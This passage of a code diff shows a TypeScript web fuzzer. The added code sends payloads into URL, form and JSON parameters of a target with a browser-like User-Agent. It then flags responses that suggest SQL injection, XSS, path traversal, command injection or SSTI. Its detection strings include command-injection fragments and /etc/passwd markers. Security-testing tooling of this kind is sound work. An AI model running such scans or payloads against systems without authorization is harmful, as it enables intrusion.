-    if (config.excludeStatusCodes?.includes(result.statusCode)) {
-      return false;
-    }
-    
-    // Size filters
-    if (config.filterSize?.min !== undefined && result.contentLength < config.filterSize.min) {
-      return false;
-    }
-    if (config.filterSize?.max !== undefined && result.contentLength > config.filterSize.max) {
-      return false;
-    }
-    
-    // Word count filters
-    if (config.filterWords?.min !== undefined && result.words < config.filterWords.min) {
-      return false;
-    }
-    if (config.filterWords?.max !== undefined && result.words > config.filterWords.max) {
-      return false;
-    }
-    
-    // Line count filters
-    if (config.filterLines?.min !== undefined && result.lines < config.filterLines.min) {
-      return false;
-    }
-    if (config.filterLines?.max !== undefined && result.lines > config.filterLines.max) {
-      return false;
-    }
-    
-    // Response time filters
-    if (config.filterResponseTime?.min !== undefined && result.responseTime < config.filterResponseTime.min) {
-      return false;
-    }
-    if (config.filterResponseTime?.max !== undefined && result.responseTime > config.filterResponseTime.max) {
-      return false;
-    }
-    
-    return true;
-  }
-
-  /**
-   * Calculate session statistics
-   * @param results - All results from session
-   * @param duration - Session duration in ms
-   * @returns Calculated statistics
-   */
-  calculateStatistics(results: FuzzResult[], duration: number): SessionStatistics {
-    const stats: SessionStatistics = {
-      totalRequests: results.length,
-      successfulRequests: 0,
-      failedRequests: 0,
-      averageResponseTime: 0,
-      minResponseTime: Infinity,
-      maxResponseTime: 0,
-      averageContentLength: 0,
-      byStatusCode: {},
-      byClassification: {} as Record<ResponseClassification, number>,
-      interestingCount: 0,
-      suspiciousCount: 0,
-      vulnerableCount: 0,
-      duration,
-      requestsPerSecond: 0
-    };
-    
-    let totalTime = 0;
-    let totalSize = 0;
-    
-    for (const r of results) {
-      // Count by status
-      if (r.statusCode >= 200 && r.statusCode < 600) {
-        stats.successfulRequests++;
-      } else {
-        stats.failedRequests++;
-      }
-      
-      // By status code
-      stats.byStatusCode[r.statusCode] = (stats.byStatusCode[r.statusCode] || 0) + 1;
-      
-      // By classification
-      stats.byClassification[r.classification] = (stats.byClassification[r.classification] || 0) + 1;
-      
-      // Interest counts
-      if (r.isInteresting) {
-        stats.interestingCount++;
-      }
-      if (r.classification === ResponseClassification.SUSPICIOUS) {
-        stats.suspiciousCount++;
-      }
-      if (r.classification === ResponseClassification.VULNERABLE) {
-        stats.vulnerableCount++;
-      }
-      
-      // Timing
-      totalTime += r.responseTime;
-      stats.minResponseTime = Math.min(stats.minResponseTime, r.responseTime);
-      stats.maxResponseTime = Math.max(stats.maxResponseTime, r.responseTime);
-      
-      // Size
-      totalSize += r.contentLength;
-    }
-    
-    // Calculate averages
-    stats.averageResponseTime = results.length > 0 ? Math.round(totalTime / results.length) : 0;
-    stats.averageContentLength = results.length > 0 ? Math.round(totalSize / results.length) : 0;
-    stats.minResponseTime = stats.minResponseTime === Infinity ? 0 : stats.minResponseTime;
-    stats.requestsPerSecond = duration > 0 ? Math.round((results.length / duration) * 1000) : 0;
-    
-    return stats;
-  }
-
-  /**
-   * Start a new fuzzing session
-   * @param config - Fuzz configuration
-   * @returns Session with results
-   */
-  async startFuzzing(config: FuzzConfig): Promise<FuzzSession> {
-    const sessionId = this.generateSessionId();
-    const payloads = this.getPayloads(config);
-    
-    // Initialize session
-    const session: FuzzSession = {
-      id: sessionId,
-      config,
-      status: 'running',
-      startTime: new Date(),
-      totalPayloads: payloads.length,
-      completedPayloads: 0,
-      results: [],
-      errors: [],
-      statistics: {
-        totalRequests: 0,
-        successfulRequests: 0,
-        failedRequests: 0,
-        averageResponseTime: 0,
-        minResponseTime: 0,
-        maxResponseTime: 0,
-        averageContentLength: 0,
-        byStatusCode: {},
-        byClassification: {} as Record<ResponseClassification, number>,
-        interestingCount: 0,
-        suspiciousCount: 0,
-        vulnerableCount: 0,
-        duration: 0,
-        requestsPerSecond: 0
-      }
-    };
-    
-    this.sessions.set(sessionId, session);
-    
-    try {
-      const concurrency = config.concurrency || 10;
-      const delay = config.delay || 0;
-      
-      // Process payloads in batches
-      for (let i = 0; i < payloads.length; i += concurrency) {
-        // Check if stopped
-        if (session.status === 'stopped') {
-          break;
-        }
-        
-        const batch = payloads.slice(i, i + concurrency);
-        
-        // Apply delay between batches if configured
-        if (delay > 0 && i > 0) {
-          await new Promise(resolve => setTimeout(resolve, delay));
-        }
-        
-        // Execute batch concurrently
-        const batchResults = await Promise.allSettled(
-          batch.map(payload => this.executeRequest(config, payload))
-        );
-        
-        // Process results
-        for (const batchResult of batchResults) {
-          session.completedPayloads++;
-          
-          if (batchResult.status === 'fulfilled' && batchResult.value !== null) {
-            session.results.push(batchResult.value);
-          } else if (batchResult.status === 'rejected') {
-            session.errors.push(batchResult.reason?.message || 'Unknown error');
-          }
-        }
-        
-        // Update statistics periodically
-        session.statistics = this.calculateStatistics(
-          session.results,
-          Date.now() - session.startTime.getTime()
-        );
-      }
-      
-      session.status = 'completed';
-      session.endTime = new Date();
-      session.statistics.duration = session.endTime.getTime() - session.startTime.getTime();
-      session.statistics.requestsPerSecond = 
-        session.statistics.duration > 0 
-          ? Math.round((session.results.length / session.statistics.duration) * 1000)
-          : 0;
-      
-    } catch (error) {
-      session.status = 'error';
-      session.errors.push(error instanceof Error ? error.message : 'Unknown error');
-      session.endTime = new Date();
-    }
-    
-    return session;
-  }
-
-  /**
-   * Stop an active session
-   * @param sessionId - Session to stop
-   * @returns True if stopped
-   */
-  stopSession(sessionId: string): boolean {
-    const session = this.sessions.get(sessionId);
-    if (session && session.status === 'running') {
-      session.status = 'stopped';
-      return true;
-    }
-    return false;
-  }
-
-  /**
-   * Get session by ID
-   * @param sessionId - Session ID
-   * @returns Session or null
-   */
-  getSession(sessionId: string): FuzzSession | null {
-    return this.sessions.get(sessionId) || null;
-  }
-
-  /**
-   * List all sessions (summaries)
-   * @returns Array of session summaries
-   */
-  listSessions(): SessionSummary[] {
-    const summaries: SessionSummary[] = [];
-    
-    for (const [, session] of this.sessions) {
-      summaries.push({
-        id: session.id,
-        targetUrl: session.config.targetUrl,
-        fuzzType: session.config.fuzzType,
-        status: session.status,
-        totalPayloads: session.totalPayloads,
-        findings: session.results.filter(r => r.isInteresting).length,
-        duration: session.endTime 
-          ? session.endTime.getTime() - session.startTime.getTime()
-          : Date.now() - session.startTime.getTime(),
-        createdAt: session.startTime
-      });
-    }
-    
-    // Sort by creation date descending
-    summaries.sort((a, b) => b.createdAt.getTime() - a.createdAt.getTime());
-    
-    return summaries;
-  }
-
-  /**
-   * Get dashboard statistics
-   * @returns Dashboard stats
-   */
-  getDashboardStats(): DashboardStats {
-    const now = Date.now();
-    let activeSessions = 0;
-    let totalRequests = 0;
-    let totalFindings = 0;
-    let totalRps = 0;
-    
-    for (const [, session] of this.sessions) {
-      if (session.status === 'running') {
-        activeSessions++;
-      }
-      totalRequests += session.results.length;
-      totalFindings += session.results.filter(r => r.isInteresting).length;
-      totalRps += session.statistics.requestsPerSecond;
-    }
-    
-    return {
-      activeSessions,
-      totalSessions: this.sessions.size,
-      totalRequests,
-      totalFindings,
-      averageRps: this.sessions.size > 0 ? Math.round(totalRps / this.sessions.size) : 0,
-      uptime: process.uptime(),
-      recentSessions: this.listSessions().slice(0, 10)
-    };
-  }
-
-  /**
-   * Get available payload sets
-   * @returns Payload set names and sizes
-   */
-  getAvailablePayloadSets(): Record<string, { name: string; size: number; description: string }> {
-    const descriptions: Record<string, string> = {
-      path_traversal: 'Path traversal and LFI payloads',
-      sql_injection: 'SQL injection test payloads',
-      xss: 'Cross-site scripting payloads',
-      command_injection: 'OS command injection payloads',
-      common_files: 'Common filename dictionary',
-      numbers: 'Numeric sequence (1-1000)',
-      characters: 'Special characters and encodings',
-      fuzzdb_paths: 'FuzzDB-inspired path names',
-      fuzzdb_params: 'FuzzDB-inspired parameter names',
-      lfi: 'Local file inclusion payloads',
-      ssrf: 'Server-side request forgery payloads',
-      open_redirect: 'Open redirect payloads',
-      ssti: 'Server-side template injection payloads',
-      user_agents: 'User-Agent strings for header fuzzing',
-      headers: 'HTTP header values for testing',
-      all: 'Combined selection of key payloads'
-    };
-    
-    const result: Record<string, { name: string; size: number; description: string }> = {};
-    
-    for (const [key, payloads] of Object.entries(PAYLOAD_SETS)) {
-      result[key] = {
-        name: key,
-        size: payloads.length,
-        description: descriptions[key] || 'Custom payload set'
-      };
-    }
-    
-    return result;
-  }
-}
-
-// ============================================================================
-// HTTP Server Setup
-// ============================================================================
-
-// Create global FuzzEngine instance
-const fuzzEngine = new FuzzEngine();
-
-/**
- * Handle CORS headers
- * @param response - Response to modify
- * @returns Response with CORS headers
- */
-function addCorsHeaders(response: Response): Response {
-  const corsHeaders = {
-    'Access-Control-Allow-Origin': '*',
-    'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
-    'Access-Control-Allow-Headers': 'Content-Type, Authorization',
-    'Access-Control-Max-Age': '86400'
-  };
-  
-  return new Response(response.body, {
-    status: response.status,
-    headers: { ...response.headers, ...corsHeaders }
-  });
+interface HttpResponse {
+  status: number;
+  statusText: string;
+  headers: Record<string, string>;
+  body: string;
+  time: number;
+  contentLength: number;
+  redirectedUrl?: string;
 }
 
 /**
- * Create standardized JSON response
- * @param success - Operation success
- * @param data - Response data
- * @param statusCode - HTTP status code
- * @param error - Optional error message
- * @returns Response object
+ * Make a REAL HTTP request with the given parameters
+ * Returns detailed response information for analysis
  */
-function createJsonResponse(success: boolean, data: unknown, statusCode = 200, error?: string): Response {
-  const body: Record<string, unknown> = { success, data };
-  if (error) body.error = error;
-  
-  return addCorsHeaders(new Response(JSON.stringify(body), {
-    status: statusCode,
-    headers: { 'Content-Type': 'application/json' }
-  }));
-}
+async function makeRealRequest(
+  url: string,
+  method: string,
+  options: {
+    headers?: Record<string, string>;
+    body?: string;
+    timeout?: number;
+    followRedirects?: boolean;
+  } = {}
+): Promise<HttpResponse> {
+  const startTime = Date.now();
+  const controller = new AbortController();
+  const timeoutId = setTimeout(() => controller.abort(), options.timeout || 15000);
 
-/**
- * Parse JSON body from request
- * @param request - Request to parse
- * @returns Parsed object or null
- */
-async function parseBody<T>(request: Request): Promise<T | null> {
   try {
-    const text = await request.text();
-    return text ? JSON.parse(text) : null;
-  } catch {
-    return null;
+    const defaultHeaders: Record<string, string> = {
+      'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+      'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+      'Accept-Language': 'en-US,en;q=0.5',
+      'Accept-Encoding': 'identity',  // Don't compress so we can measure real sizes
+      'Cache-Control': 'no-cache',
+      'Pragma': 'no-cache',
+      ...options.headers,
+    };
+
+    const fetchOptions: RequestInit = {
+      method,
+      signal: controller.signal,
+      redirect: options.followRedirects ? 'follow' : 'manual',
+      headers: defaultHeaders,
+    };
+
+    if (options.body && method !== 'GET' && method !== 'HEAD') {
+      fetchOptions.body = options.body;
+    }
+
+    const response = await fetch(url, fetchOptions);
+    const elapsed = Date.now() - startTime;
+    const body = await response.text();
+
+    const headers: Record<string, string> = {};
+    response.headers.forEach((value, key) => {
+      headers[key.toLowerCase()] = value;
+    });
+
+    let redirectedUrl: string | undefined;
+    if (response.type === 'opaqueredirect') {
+      redirectedUrl = 'Redirected (opaque)';
+    }
+
+    const headerLength = parseInt(headers['content-length'] || '0', 10);
+    const contentLength = headerLength > 0 ? headerLength : body.length;
+
+    return {
+      status: response.status,
+      statusText: response.statusText,
+      headers,
+      body,
+      time: elapsed,
+      contentLength,
+      redirectedUrl,
+    };
+  } catch (error: unknown) {
+    const elapsed = Date.now() - startTime;
+    const err = error as Error;
+    
+    if (err.name === 'AbortError') {
+      throw new Error(`Request timeout after ${options.timeout || 15000}ms`);
+    }
+    
+    throw error;
+  } finally {
+    clearTimeout(timeoutId);
   }
 }
 
-// Start server
-const server = serve({
-  port: 3031,
-  async fetch(request: Request): Promise<Response> {
-    const url = new URL(request.url);
-    const path = url.pathname;
-    const method = request.method;
-    
-    // CORS preflight
-    if (method === 'OPTIONS') {
-      return addCorsHeaders(new Response(null, { status: 204 }));
+// ============================================================================
+// URL Building Functions
+// ============================================================================
+
+/**
+ * Build URL with payload injected at the specified position
+ */
+function buildUrlWithPayload(
+  baseUrl: string,
+  method: string,
+  position: string | undefined,
+  payload: string,
+  contentType?: string
+): { url: string; body?: string; headers?: Record<string, string> } {
+  try {
+    const urlObj = new URL(baseUrl);
+
+    if (method === 'GET' || method === 'HEAD') {
+      // For GET requests, inject into query parameter
+      if (position) {
+        urlObj.searchParams.set(position, payload);
+      } else {
+        // If no position specified, append as query param
+        urlObj.searchParams.set('input', payload);
+      }
+      return { url: urlObj.toString() };
+    } else {
+      // For POST/PUT/PATCH, handle different content types
+      if (contentType?.includes('application/json')) {
+        // JSON body injection
+        const jsonBody = position ? { [position]: payload } : { input: payload };
+        return {
+          url: urlObj.toString(),
+          body: JSON.stringify(jsonBody),
+          headers: { 'Content-Type': 'application/json' },
+        };
+      } else if (contentType?.includes('application/x-www-form-urlencoded')) {
+        // Form data injection
+        const formData = position ? `${position}=${encodeURIComponent(payload)}` : `input=${encodeURIComponent(payload)}`;
+        return {
+          url: urlObj.toString(),
+          body: formData,
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        };
+      } else {
+        // Default form data
+        const formData = position ? `${position}=${encodeURIComponent(payload)}` : `input=${encodeURIComponent(payload)}`;
+        return {
+          url: urlObj.toString(),
+          body: formData,
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        };
+      }
     }
+  } catch {
+    // If URL parsing fails, just append payload
+    return { url: `${baseUrl}${baseUrl.includes('?') ? '&' : '?'}input=${encodeURIComponent(payload)}` };
+  }
+}
+
+/**
+ * Build URL for path-based fuzzing (directory/file brute forcing)
+ */
+function buildPathUrl(baseUrl: string, payload: string): string {
+  try {
+    const urlObj = new URL(baseUrl);
+    // Replace last path segment or add new one
+    const pathname = urlObj.pathname.endsWith('/') 
+      ? urlObj.pathname + payload 
+      : urlObj.pathname.replace(/\/[^\/]*$/, '/') + payload;
+    urlObj.pathname = pathname;
+    return urlObj.toString();
+  } catch {
+    return `${baseUrl.replace(/\/$/, '')}/${payload}`;
+  }
+}
+
+// ============================================================================
+// Anomaly Detection Functions (REAL Analysis)
+// ============================================================================
+
+interface AnomalyDetection {
+  type: AnomalyType;
+  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+  reason: string;
+  evidence?: string;
+}
+
+interface BaselineData {
+  statusCode: number;
+  contentLength: number;
+  words: number;
+  lines: number;
+  responseTime: number;
+}
+
+/**
+ * Detect anomalies in HTTP response compared to baseline
+ * This is where we identify potential vulnerabilities
+ */
+function detectAnomalies(
+  response: HttpResponse,
+  baseline: BaselineData | null,
+  payload: string
+): AnomalyDetection[] {
+  const anomalies: AnomalyDetection[] = [];
+
+  // Status code anomalies
+  if (response.status >= 500) {
+    anomalies.push({
+      type: 'server-error',
+      severity: 'medium',
+      reason: `Server error (${response.status}) - possible crash or unhandled exception`,
+    });
+  }
+
+  if (response.status === 422 || response.status === 400) {
+    // Check if this is interesting (might indicate input reached backend logic)
+    if (payload.includes("'") || payload.includes('"') || payload.includes('<')) {
+      anomalies.push({
+        type: 'client-error',
+        severity: 'low',
+        reason: `Input rejection (${response.status}) - payload may have reached backend`,
+      });
+    }
+  }
+
+  // Time-based anomalies (could indicate blind injection)
+  if (response.time > 10000) {
+    anomalies.push({
+      type: 'slow-response',
+      severity: 'high',
+      reason: `Slow response (${response.time}ms) - possible time-based blind injection`,
+    });
+  } else if (response.time > 5000) {
+    anomalies.push({
+      type: 'slow-response',
+      severity: 'medium',
+      reason: `Moderate delay (${response.time}ms) - worth investigating`,
+    });
+  }
+
+  // Size anomalies
+  if (baseline) {
+    const sizeRatio = response.contentLength / (baseline.contentLength || 1);
     
+    if (response.contentLength > 1000000) {
+      anomalies.push({
+        type: 'large-response',
+        severity: 'low',
+        reason: `Very large response (${response.contentLength} bytes)`,
+      });
+    } else if (sizeRatio > 3 && response.contentLength > 1000) {
+      anomalies.push({
+        type: 'large-response',
+        severity: 'medium',
+        reason: `Response significantly larger than baseline (${Math.round(sizeRatio)}x)`,
+      });
+    } else if (sizeRatio < 0.3 && response.contentLength < 500 && response.status === 200) {
+      anomalies.push({
+        type: 'small-response',
+        severity: 'low',
+        reason: `Response significantly smaller than baseline (${Math.round(sizeRatio)}x)`,
+      });
+    }
+
+    // Status change detection
+    if (response.status !== baseline.statusCode) {
+      anomalies.push({
+        type: 'status-change',
+        severity: 'medium',
+        reason: `Status changed from ${baseline.statusCode} to ${response.status}`,
+      });
+    }
+  }
+
+  // Reflection detection (input appears in output)
+  const escapedPayload = payload.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+  if (escapedPayload.length > 2 && escapedPayload.length < 100) {
+    try {
+      const reflectionRegex = new RegExp(escapedPayload.replace(/[<>]/g, '.'), 'gi');
+      if (reflectionRegex.test(response.body)) {
+        anomalies.push({
+          type: 'reflection',
+          severity: getReflectionSeverity(payload),
+          reason: 'Input reflected in response body',
+          evidence: truncate(response.body.match(reflectionRegex)?.[0] || '', 100),
+        });
+      }
+    } catch {
+      // Skip invalid regex
+    }
+  }
+
+  // Error message detection
+  const errorPatterns = [
+    /sql\s*syntax/i,
+    /mysql/i,
+    /postgresql/i,
+    /oracle/i,
+    /sqlite/i,
+    /unclosed quotation mark/i,
+    /unterminated string/i,
+    /quoted string not properly terminated/i,
+    /syntax error/i,
+    /fatal error/i,
+    /exception/i,
+    /stack trace/i,
+    /warning:\s*\w+/i,
+    /parse error/i,
+    /unexpected token/i,
+  ];
+
+  for (const pattern of errorPatterns) {
+    if (pattern.test(response.body)) {
+      anomalies.push({
+        type: 'error-message',
+        severity: 'high',
+        reason: `Error message detected: ${pattern.source}`,
+        evidence: truncate(response.body.match(pattern)?.[0] || '', 150),
+      });
+      break;
+    }
+  }
+
+  // Specific vulnerability signatures
+  checkVulnerabilitySignatures(response, payload, anomalies);
+
+  return anomalies;
+}
+
+/**
+ * Determine severity of reflected input based on payload type
+ */
+function getReflectionSeverity(payload: string): 'critical' | 'high' | 'medium' | 'low' | 'info' {
+  const lowerPayload = payload.toLowerCase();
+  
+  // XSS payloads reflected are critical
+  if (lowerPayload.includes('<script') || lowerPayload.includes('onerror') || lowerPayload.includes('onload')) {
+    return 'critical';
+  }
+  if (lowerPayload.includes('<img') || lowerPayload.includes('<svg') || lowerPayload.includes('<iframe')) {
+    return 'critical';
+  }
+  if (lowerPayload.includes('javascript:') || lowerPayload.includes('alert(')) {
+    return 'critical';
+  }
+  
+  // SQL injection reflected is high
+  if (lowerPayload.includes("or '1'='1") || lowerPayload.includes("union select")) {
+    return 'high';
+  }
+  if (lowerPayload.includes("' or ") || lowerPayload.includes("' --")) {
+    return 'high';
+  }
+  
+  // Path traversal reflected is high
+  if (lowerPayload.includes('../etc/') || lowerPayload.includes('..\\..\\')) {
+    return 'high';
+  }
+  
+  // Command injection reflected is critical
+  if (lowerPayload.includes('; cat ') || lowerPayload.includes('| cat ') || lowerPayload.includes('$(cat')) {
+    return 'critical';
+  }
+  if (lowerPayload.includes('; whoami') || lowerPayload.includes('| whoami')) {
+    return 'critical';
+  }
+  
+  // General reflection is medium
+  return 'medium';
+}
+
+/**
+ * Check for specific vulnerability signatures in response
+ */
+function checkVulnerabilitySignatures(
+  response: HttpResponse,
+  payload: string,
+  anomalies: AnomalyDetection[]
+): void {
+  const body = response.body.toLowerCase();
+  const lowerPayload = payload.toLowerCase();
+
+  // SQL Injection signatures
+  if (lowerPayload.includes("'") || lowerPayload.includes('"')) {
+    if (body.includes('sql syntax') || body.includes('mysql') || body.includes('sqlstate')) {
+      if (!anomalies.some(a => a.reason.includes('SQL'))) {
+        anomalies.push({
+          type: 'error-message',
+          severity: 'critical',
+          reason: 'SQL error in response - possible SQL injection vulnerability!',
+          evidence: truncate(body.match(/sql[^.]*/i)?.[0] || '', 150),
+        });
+      }
+    }
+  }
+
+  // XSS signature - check if HTML tags are rendered (not escaped)
+  if (lowerPayload.includes('<script') || lowerPayload.includes('<img')) {
+    // If we see our tag without escaping, it's likely vulnerable
+    if (body.includes('<script') || body.includes('onerror=')) {
+      if (!anomalies.some(a => a.reason.includes('XSS'))) {
+        anomalies.push({
+          type: 'reflection',
+          severity: 'critical',
+          reason: 'Possible XSS - HTML tag injected without proper escaping!',
+        });
+      }
+    }
+  }
+
+  // Path traversal signature
+  if (lowerPayload.includes('/etc/passwd') || lowerPayload.includes('passwd')) {
+    if (body.includes('root:') || body.includes('nobody:') || body.includes('daemon:')) {
+      if (!anomalies.some(a => a.reason.includes('path traversal'))) {
+        anomalies.push({
+          type: 'error-message',
+          severity: 'critical',
+          reason: 'File contents leaked - Path traversal vulnerability confirmed!',
+          evidence: truncate(body.substring(0, 200), 200),
+        });
+      }
+    }
+  }
+
+  // Command injection signature
+  if (lowerPayload.includes('whoami') || lowerPayload.includes('id') || lowerPayload.includes('uname')) {
+    if ((body.includes('uid=') && body.includes('gid=')) || 
+        body.includes('root') ||
+        body.includes('linux') || body.includes('darwin')) {
+      if (!anomalies.some(a => a.reason.includes('command'))) {
+        anomalies.push({
+          type: 'error-message',
+          severity: 'critical',
+          reason: 'Command output in response - Command injection vulnerability confirmed!',
+          evidence: truncate(body.substring(0, 200), 200),
+        });
+      }
+    }
+  }
+
+  // SSTI signature
+  if (lowerPayload.includes('{{') || lowerPayload.includes('${') || lowerPayload.includes('{%')) {
+    if (body.includes('49') || body.includes('7777777') || body.includes('module')) {
+      if (!anomalies.some(a => a.reason.includes('template'))) {
+        anomalies.push({
+          type: 'error-message',
+          severity: 'critical',
+          reason: 'Template expression evaluated - SSTI vulnerability likely!',
+          evidence: truncate(body.substring(0, 200), 200),
+        });
+      }
+    }
+  }
+}
+
+/**
+ * Classify response based on detected anomalies
+ */
+function classifyResponse(anomalies: AnomalyDetection[]): {
+  classification: ResponseClassification;
+  isInteresting: boolean;
+  interestReason: string;
+  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+} {
+  if (anomalies.length === 0) {
+    return {
+      classification: ResponseClassification.NORMAL,
+      isInteresting: false,
+      interestReason: '',
+      severity: 'info',
+    };
+  }
+
+  // Find highest severity anomaly
+  const severities: Array<'critical' | 'high' | 'medium' | 'low' | 'info'> = ['critical', 'high', 'medium', 'low', 'info'];
+  const maxSeverity = anomalies.reduce((max, curr) => {
+    const maxIdx = severities.indexOf(max.severity);
+    const currIdx = severities.indexOf(curr.severity);
+    return currIdx > maxIdx ? curr : max;
+  }, anomalies[0]);
+
+  const hasCriticalOrHigh = anomalies.some(a => 
+    a.severity === 'critical' || a.severity === 'high'
+  );
+
+  if (hasCriticalOrHigh) {
+    return {
+      classification: ResponseClassification.VULNERABLE,
+      isInteresting: true,
+      interestReason: anomalies.map(a => a.reason).join('; '),
+      severity: maxSeverity.severity,
+    };
+  }
+
+  if (anomalies.some(a => a.severity === 'medium')) {
+    return {
+      classification: ResponseClassification.SUSPICIOUS,
+      isInteresting: true,
+      interestReason: anomalies.map(a => a.reason).join('; '),
+      severity: 'medium',
+    };
+  }
+
+  return {
+    classification: ResponseClassification.INTERESTING,
+    isInteresting: true,
+    interestReason: anomalies.map(a => a.reason).join('; '),
+    severity: 'low',
+  };
+}
+
+// ============================================================================
+// Main Fuzzing Execution
+// ============================================================================
+
+/**
+ * Execute a single fuzz request with the given payload
+ */
+async function executeFuzzRequest(
+  config: FuzzConfig,
+  payload: string,
+  mutationType: MutationType,
+  baseline: BaselineData | null
+): Promise<FuzzResult> {
+  const id = generateId();
+  const timestamp = new Date();
+  const method = config.method || 'GET';
+
+  // Build the request URL/body based on configuration
+  const { url, body, headers } = buildUrlWithPayload(
+    config.targetUrl,
+    method,
+    config.position,
+    payload,
+    config.contentType
+  );
+
+  try {
+    const response = await makeRealRequest(url, method, {
+      headers: { ...config.headers, ...headers },
+      body: body,
+      timeout: config.timeout || 15000,
+      followRedirects: config.followRedirects || false,
+    });
+
+    // Detect anomalies
+    const anomalies = detectAnomalies(response, baseline, payload);
+    
+    // Classify response
+    const { classification, isInteresting, interestReason, severity } = classifyResponse(anomalies);
+
+    // Get redirect URL if present
+    const redirectUrl = response.redirectedUrl || response.headers['location'] || null;
+
+    // Extract most significant anomaly
+    const primaryAnomaly = anomalies.length > 0 ? anomalies[0].type : undefined;
+    const primaryEvidence = anomalies.find(a => a.evidence)?.evidence;
+
+    // Apply filters
+    const matchedFilters: string[] = [];
+    
+    if (config.filterStatusCodes && !config.filterStatusCodes.includes(response.status)) {
+      matchedFilters.push(`status:${response.status}`);
+    }
+    if (config.excludeStatusCodes?.includes(response.status)) {
+      matchedFilters.push(`exclude_status:${response.status}`);
+    }
+    if (config.filterSize) {
+      if (config.filterSize.min && response.contentLength < config.filterSize.min) {
+        matchedFilters.push(`size_min`);
+      }
+      if (config.filterSize.max && response.contentLength > config.filterSize.max) {
+        matchedFilters.push(`size_max`);
+      }
+    }
+    if (config.filterResponseTime) {
+      if (config.filterResponseTime.min && response.time < config.filterResponseTime.min) {
+        matchedFilters.push(`time_min`);
+      }
+      if (config.filterResponseTime.max && response.time > config.filterResponseTime.max) {
+        matchedFilters.push(`time_max`);
+      }
+    }
+
+    return {
+      id,
+      payload,
+      payloadType: mutationType,
+      url,
+      method,
+      statusCode: response.status,
+      statusText: response.statusText,
+      classification,
+      contentLength: response.contentLength,
+      words: countWords(response.body),
+      lines: countLines(response.body),
+      responseTime: response.time,
+      contentType: response.headers['content-type'] || null,
+      headers: response.headers,
+      redirectUrl,
+      bodyPreview: config.showBodyPreview ? truncate(response.body, config.bodyPreviewLength || 300) : '',
+      timestamp,
+      matchedFilters,
+      isInteresting: isInteresting && matchedFilters.length === 0,
+      interestReason: isInteresting ? interestReason : undefined,
+      anomaly: primaryAnomaly,
+      evidence: primaryEvidence,
+      severity: isInteresting ? severity : undefined,
+    };
+  } catch (error) {
+    const err = error as Error;
+    return {
+      id,
+      payload,
+      payloadType: mutationType,
+      url,
+      method,
+      statusCode: 0,
+      statusText: 'Error',
+      classification: ResponseClassification.ERROR,
+      contentLength: 0,
+      words: 0,
+      lines: 0,
+      responseTime: 0,
+      contentType: null,
+      headers: {},
+      redirectUrl: null,
+      bodyPreview: '',
+      timestamp,
+      matchedFilters: [],
+      isInteresting: true,  // Errors can be interesting
+      interestReason: `Connection error: ${err.message}`,
+      anomaly: 'connection-error',
+      severity: 'low',
+    };
+  }
+}
+
+/**
+ * Get baseline response for comparison
+ */
+async function getBaseline(config: FuzzConfig): Promise<BaselineData> {
+  const baselinePayload = config.baselinePayload || 'BASELINE_TEST_12345';
+  const method = config.method || 'GET';
+  
+  const { url, body, headers } = buildUrlWithPayload(
+    config.targetUrl,
+    method,
+    config.position,
+    baselinePayload,
+    config.contentType
+  );
+
+  try {
+    const response = await makeRealRequest(url, method, {
+      headers: { ...config.headers, ...headers },
+      body: body,
+      timeout: config.timeout || 15000,
+      followRedirects: config.followRedirects || false,
+    });
+
+    return {
+      statusCode: response.status,
+      contentLength: response.contentLength,
+      words: countWords(response.body),
+      lines: countLines(response.body),
+      responseTime: response.time,
+    };
+  } catch {
+    // Return default baseline if request fails
+    return {
+      statusCode: 200,
+      contentLength: 0,
+      words: 0,
+      lines: 0,
+      responseTime: 0,
+    };
+  }
+}
+
+/**
+ * Generate all payloads based on mutation types
+ */
+function generateAllPayloads(mutations: MutationType[], customPayloads?: string[]): Array<{ payload: string; type: MutationType }> {
+  const allPayloads: Array<{ payload: string; type: MutationType }> = [];
+
+  // Add custom payloads first
+  if (customPayloads && customPayloads.length > 0) {
+    for (const p of customPayloads) {
+      allPayloads.push({ payload: p, type: MutationType.SQL_INJECTION });  // Default type for custom
+    }
+  }
+
+  // Add payloads from selected mutation types
+  for (const mutation of mutations) {
+    const payloads = PAYLOAD_REGISTRY[mutation];
+    if (payloads) {
+      for (const p of payloads) {
+        allPayloads.push({ payload: p, type: mutation });
+      }
+    }
+  }
+
+  return allPayloads;
+}
+
+/**
+ * Execute complete fuzzing session
+ */
+async function executeFuzzSession(config: FuzzConfig): Promise<FuzzSession> {
+  const sessionId = config.sessionId || generateId();
+  const startTime = new Date();
+  
+  console.log(`[${getTimestamp()}] Starting fuzz session: ${sessionId}`);
+  console.log(`[${getTimestamp()}] Target: ${config.targetUrl}`);
+
+  // Get baseline for comparison
+  console.log(`[${getTimestamp()}] Establishing baseline...`);
+  const baseline = await getBaseline(config);
+  console.log(`[${getTimestamp()}] Baseline established: ${JSON.stringify(baseline)}`);
+
+  // Generate payloads
+  const mutations = config.mutations || [MutationType.ALL];
+  const allPayloads = generateAllPayloads(mutations, config.customPayloads);
+  console.log(`[${getTimestamp()}] Generated ${allPayloads.length} payloads`);
+
+  const results: FuzzResult[] = [];
+  const errors: string[] = [];
+  const concurrency = config.concurrency || 5;
+
+  // Process payloads in batches
+  for (let i = 0; i < allPayloads.length; i += concurrency) {
+    const batch = allPayloads.slice(i, i + concurrency);
+    
+    // Add delay between batches if configured
+    if (i > 0 && config.delay) {
+      await new Promise(resolve => setTimeout(resolve, config.delay));
+    }
+
+    const batchResults = await Promise.allSettled(
+      batch.map(({ payload, type }) => executeFuzzRequest(config, payload, type, baseline))
+    );
+
+    for (const result of batchResults) {
+      if (result.status === 'fulfilled') {
+        results.push(result.value);
+        
+        // Log interesting findings immediately
+        if (result.value.isInteresting) {
+          console.log(`[${getTimestamp()}] [!] INTERESTING: ${result.value.payload.substring(0, 50)} -> ${result.value.statusCode} (${result.value.severity}) - ${result.value.interestReason}`);
+        }
+      } else {
+        errors.push(result.reason?.message || 'Unknown error');
+      }
+    }
+
+    // Progress logging every 50 requests
+    if ((i + concurrency) % 50 < concurrency && i + concurrency < allPayloads.length) {
